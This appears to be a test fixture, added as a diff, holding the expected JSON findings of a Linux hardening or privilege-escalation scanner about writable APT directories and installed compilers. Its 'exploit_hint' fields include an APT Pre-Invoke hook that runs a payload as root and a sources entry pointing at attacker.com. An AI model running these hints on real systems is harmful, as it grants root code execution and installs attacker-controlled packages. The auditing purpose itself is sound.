@@ -1,0 +1,61 @@
+[
+  {
+    "name": "apt",
+    "path": "<TMPDIR>/apt.conf.d",
+    "risk_level": "CRITICAL",
+    "is_dangerous": true,
+    "reason": "APT configuration & hook directory is writable. Dropping an APT config allows arbitrary command execution as root during package operations.",
+    "exploit_hint": "echo 'APT::Update::Pre-Invoke {\"/tmp/payload.sh\";};' > /etc/apt/apt.conf.d/00exploit",
+    "is_hook_dir": true,
+    "remediation": "chown root:root <TMPDIR>/apt.conf.d && chmod 0755 <TMPDIR>/apt.conf.d",
+    "compliance_tag": "CIS-Linux-1.2.1 / DISA-STIG-V-230260"
+  },
+  {
+    "name": "apt",
+    "path": "<TMPDIR>/sources.list.d/00exploit",
+    "risk_level": "HIGH",
+    "is_dangerous": true,
+    "reason": "Existing package configuration file '<TMPDIR>/sources.list.d/00exploit' is writable by unprivileged user.",
+    "exploit_hint": "echo 'deb http://attacker.com/ debian main' > /etc/apt/sources.list.d/evil.list",
+    "remediation": "chown root:root <TMPDIR>/sources.list.d/00exploit && chmod 0644 <TMPDIR>/sources.list.d/00exploit",
+    "compliance_tag": "CIS-Linux-1.2.1 / DISA-STIG-V-230260"
+  },
+  {
+    "name": "gcc",
+    "path": "<TMPDIR>/bin/gcc",
+    "risk_level": "INFO",
+    "is_dangerous": true,
+    "reason": "GNU C Compiler ('gcc') is installed at <TMPDIR>/bin/gcc. Facilitates local payload compilation and operational weaponization.",
+    "exploit_hint": "gcc -o /tmp/exploit /tmp/exploit.c",
+    "remediation": "Restrict compiler execution to administrators: chmod 0700 <TMPDIR>/bin/gcc",
+    "compliance_tag": "CIS-Linux-2.2 / NIST-CM-7"
+  },
+  {
+    "name": "make",
+    "path": "<TMPDIR>/bin/make",
+    "risk_level": "INFO",
+    "is_dangerous": true,
+    "reason": "Build automation tool ('make') is installed at <TMPDIR>/bin/make. Facilitates local payload compilation and operational weaponization.",
+    "exploit_hint": "make -f /tmp/Makefile",
+    "remediation": "Restrict compiler execution to administrators: chmod 0700 <TMPDIR>/bin/make",
+    "compliance_tag": "CIS-Linux-2.2 / NIST-CM-7"
+  },
+  {
+    "name": "gcc",
+    "path": "<TMPDIR>/bin/gcc",
+    "risk_level": "INFO",
+    "is_dangerous": false,
+    "reason": "GNU C Compiler ('gcc') is installed at <TMPDIR>/bin/gcc.",
+    "remediation": "Restrict compiler execution to administrators: chmod 0700 <TMPDIR>/bin/gcc",
+    "compliance_tag": "CIS-Linux-2.2 / NIST-CM-7"
+  },
+  {
+    "name": "make",
+    "path": "<TMPDIR>/bin/make",
+    "risk_level": "INFO",
+    "is_dangerous": false,
+    "reason": "Build automation tool ('make') is installed at <TMPDIR>/bin/make.",
+    "remediation": "Restrict compiler execution to administrators: chmod 0700 <TMPDIR>/bin/make",
+    "compliance_tag": "CIS-Linux-2.2 / NIST-CM-7"
+  }
+]
